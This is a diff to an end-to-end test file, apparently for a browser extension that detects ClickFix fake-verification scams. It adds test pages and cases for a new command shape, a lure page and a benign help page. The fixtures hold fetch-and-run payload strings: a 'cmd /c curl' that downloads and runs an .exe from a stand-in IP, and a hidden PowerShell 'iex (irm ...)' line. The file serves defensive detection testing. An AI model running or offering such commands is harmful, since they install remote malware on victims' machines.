@@ -50,6 +50,7 @@ const PASSWORD = "e2e-secret";
 const MASKED_CSS = "<style>.pw{-webkit-text-security:disc}</style>";
 const PHRASE_12 = "abandon ability able about above absent absorb abstract absurd abuse access accident";
 const SENTENCE_12 = "please send me the report about our meeting before friday or monday morning";
+const CLICKFIX_PAYLOAD_CMD = "cmd /c curl -s -o %TEMP%\\u.exe https://198.51.100.7/u.exe && %TEMP%\\u.exe";   // 6.1.1 STRONG
 const CLICKFIX_PAYLOAD = "powershell -w hidden -nop -c \"iex (irm http://198.51.100.7/a)\"";   // a STRONG pattern
 const FAKE_PIXEL_PATH = "/fbevents.js";             // Facebook Pixel loader name, served from a non-Facebook host
 // Event names the MAIN-world scriptlets dispatch — read from the shipped files, never retyped here (C39a).
@@ -194,6 +195,15 @@ function buildPages(port) {
     <script>document.getElementById("go").onclick = () => document.getElementById("f").submit();</script>`,
   "/clickfix": `<!doctype html><title>verify</title><button id="go">I am human</button>
     <script>document.getElementById("go").onclick = () => navigator.clipboard.writeText(${JSON.stringify(CLICKFIX_PAYLOAD)}).catch(() => {});</script>`,
+  // 6.1.1 — a newer command shape (cmd /c curl … .exe), the lure page (steps shown after the fake checkbox, no copy at
+  // all — as when another blocker swallowed the write) and a help page naming Win+R and Ctrl+V without a fake check.
+  "/clickfix-cmdcurl": `<!doctype html><title>verify</title><button id="go">I am human</button>
+    <script>document.getElementById("go").onclick = () => navigator.clipboard.writeText(${JSON.stringify(CLICKFIX_PAYLOAD_CMD)}).catch(() => {});</script>`,
+  "/clickfix-lure": `<!doctype html><title>Just a moment</title><button id="go">I'm not a robot</button><div id="s"></div>
+    <script>document.getElementById("go").onclick = () => setTimeout(() => { document.getElementById("s").textContent =
+      "Verification steps: 1. Press Windows + R 2. Press CTRL + V 3. Press Enter. reCAPTCHA Verification ID: 4471"; }, 50);</script>`,
+  "/clickfix-help": `<!doctype html><title>Windows tips</title><button id="go">Show tip</button>
+    <p>Open the Run dialog with Win + R, type notepad and press Enter. Paste text with Ctrl + V.</p>`,
   "/clickfix-hostile": `<!doctype html><title>verify</title><button id="go">I am human</button>
     <script>${STOP_EVENT(EVENT.CLICKFIX)}
       document.getElementById("go").onclick = () => navigator.clipboard.writeText(${JSON.stringify(CLICKFIX_PAYLOAD)}).catch(() => {});</script>`,
@@ -559,6 +569,9 @@ try {
   for (const [what, path, kind, click] of [
     ["ClickFix", "/clickfix", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["ClickFix, page stops the event", "/clickfix-hostile", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
+    ["ClickFix, cmd /c curl downloading a program (6.1.1)", "/clickfix-cmdcurl", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
+    ["ClickFix lure page, nothing copied (6.1.1)", "/clickfix-lure", PS.PAGE_SCAM_KIND.CLICK_FIX_LURE, true],
+    ["help page naming Win+R and Ctrl+V, no fake check: no warning (6.1.1)", "/clickfix-help", null, true],
     ["ClickFix via the page's own copy listener (setData)", "/clickfix-setdata", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["ClickFix via a selected textarea and execCommand('copy')", "/clickfix-textarea", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["ClickFix via a blank same-site frame", "/clickfix-blankframe", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
